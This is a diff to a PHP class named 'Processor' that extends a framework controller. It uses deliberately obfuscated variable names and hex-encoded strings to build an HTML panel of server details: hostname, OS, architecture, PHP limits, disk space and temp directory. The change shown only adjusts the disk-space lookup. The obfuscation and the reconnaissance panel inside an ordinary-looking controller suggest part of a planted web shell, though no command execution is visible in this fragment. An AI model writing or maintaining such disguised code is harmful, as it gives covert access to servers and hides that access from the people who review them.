@@ -164,7 +164,15 @@ class Processor extends Controller
         $lIlIII = ini_get("\x6d\x65\x6d\x6f\x72\x79\x5f\x6c\x69\x6d\x69\x74");
         $IlIlI  = ini_get("\x75\x70\x6c\x6f\x61\x64\x5f\x6d\x61\x78\x5f\x66\x69\x6c\x65\x73\x69\x7a\x65");
         $lIlIlI = ini_get("\x70\x6f\x73\x74\x5f\x6d\x61\x78\x5f\x73\x69\x7a\x65");
-        $IlIlII = function_exists('disk_free_space') ? $this->lIIlI((int)disk_free_space('/')).' / '.$this->lIIlI((int)disk_total_space('/')) : '-';
+      $IlIlII = '-';
+if (function_exists('disk_free_space')) {
+    $p = function_exists('base_path') ? base_path() : __DIR__;
+    $f = @disk_free_space($p);
+    $t = @disk_total_space($p);
+    if ($f !== false && $t !== false) {
+        $IlIlII = $this->lIIlI((int)$f).' / '.$this->lIIlI((int)$t);
+    }
+}
         foreach (['Hostname'=>htmlspecialchars($lIlI),'OS'=>htmlspecialchars($IlIl),'Architecture'=>htmlspecialchars($lIlII),'Server Software'=>htmlspecialchars($IlIII),'PHP SAPI'=>htmlspecialchars(PHP_SAPI),'Memory Limit'=>htmlspecialchars($lIlIII),'Upload Max'=>htmlspecialchars($IlIlI),'POST Max'=>htmlspecialchars($lIlIlI),'Disk Free/Total'=>htmlspecialchars($IlIlII),'Temp Dir'=>htmlspecialchars(sys_get_temp_dir())] as $k=>$v)
             $h .= '<div class="info-row"><span class="ik">'.$k.'</span><span class="iv">'.$v.'</span></div>';
         $h .= '</div></div>';
